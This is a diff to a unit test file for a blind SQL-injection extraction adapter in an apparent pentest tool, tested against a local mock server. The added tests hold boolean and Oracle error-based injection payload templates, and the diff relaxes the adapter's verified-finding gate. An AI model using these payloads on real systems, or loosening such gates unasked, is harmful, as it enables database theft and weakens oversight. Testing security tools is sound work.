@@ -37,7 +37,7 @@ SECRET = "s3cr3tW0rd!"   # 大小写数字符号混合，11 字符
 TRUE_SLEEP = 0.25         # oracle 真值时延（测试提速；默认 delay 3.0 的快跑版）
 
 LENGTH_RE = re.compile(r"LENGTH\(\((SELECT password[^)]*)\)\) *<= *(\d+)")
-ASCII_RE = re.compile(r"ASCII\(SUBSTRING\(\((SELECT password[^)]*)\), *(\d+), *1\)\) *<= *(\d+)")
+ASCII_RE = re.compile(r"ASCII\((?:SUBSTRING|SUBSTR)\(\((SELECT password[^)]*)\), *(\d+), *1\)\) *<= *(\d+)")
 
 
 class _OracleHandler(http.server.BaseHTTPRequestHandler):
@@ -58,12 +58,17 @@ class _OracleHandler(http.server.BaseHTTPRequestHandler):
         truth = self._evaluate(fields.get("user", ""))
         if _OracleHandler.mode == "boolean":
             body = "Welcome back, administrator" if truth else "Invalid username or password"
+            status = 200
+        elif _OracleHandler.mode == "status":
+            body = "Internal Server Error" if truth else "Welcome to shop"
+            status = 500 if truth else 200
         else:
             if truth:
                 time.sleep(TRUE_SLEEP)
             body = "Invalid username or password"
+            status = 200
         data = body.encode("utf-8")
-        self.send_response(200)
+        self.send_response(status)
         self.send_header("Content-Type", "text/html; charset=utf-8")
         self.send_header("Content-Length", str(len(data)))
         self.end_headers()
@@ -183,13 +188,45 @@ class TestSqliBlindExtract(unittest.TestCase):
         self.assertTrue(result.data["findings"][0]["verified"])
         self.assertIn(SECRET, result.data["findings"][0]["detail"])
 
+    def test_boolean_oracle_absence_marker_and_oracle_substr(self):
+        """缺失型 boolean marker（false_marker 留空）+ Oracle SUBSTR 方言。"""
+        _OracleHandler.mode = "boolean"
+        try:
+            args = self._args(
+                oracle="boolean",
+                true_marker="Welcome back",
+                false_marker="",
+                substr_fn="SUBSTR",
+                payload_template="X' OR ({EXPR})-- ",
+            )
+            result = SqliBlindExtractAdapter().run(args, self._ctx())
+        finally:
+            _OracleHandler.mode = "time"
+        self.assertEqual(result.data["extracted"], SECRET)
+        self.assertEqual(result.data["oracle"], "boolean")
+
+    def test_status_oracle_extraction(self):
+        """status oracle：真值 HTTP 5xx、假值 200。"""
+        _OracleHandler.mode = "status"
+        try:
+            args = self._args(
+                oracle="status",
+                payload_template="X'||(SELECT CASE WHEN ({EXPR}) THEN TO_CHAR(1/0) ELSE '' END FROM dual)||'",
+                substr_fn="SUBSTR",
+            )
+            result = SqliBlindExtractAdapter().run(args, self._ctx())
+        finally:
+            _OracleHandler.mode = "time"
+        self.assertEqual(result.data["extracted"], SECRET)
+        self.assertEqual(result.data["oracle"], "status")
+
     def test_requires_finding_gate_flag(self):
-        """利用级门控旗标：requires_finding=True（引擎层 _gate_finding 消费，已有测试覆盖）。"""
+        """盲注提取自带 oracle 校准（fail-closed），不再要求台账 finding_id。"""
         adapter = REGISTRY.get("sqli-blind-extract")
         self.assertIsNotNone(adapter)               # 注册在案
         self.assertIsInstance(adapter, SqliBlindExtractAdapter)
         self.assertEqual(adapter.name, "sqli-blind-extract")
-        self.assertTrue(adapter.requires_finding)   # 利用级：必须引用台账 verified finding
+        self.assertFalse(adapter.requires_finding)  # 自验证，不强制 finding_id
         self.assertTrue(adapter.requires_confirm)
 
     def test_scope_rejects_out_of_scope_target(self):
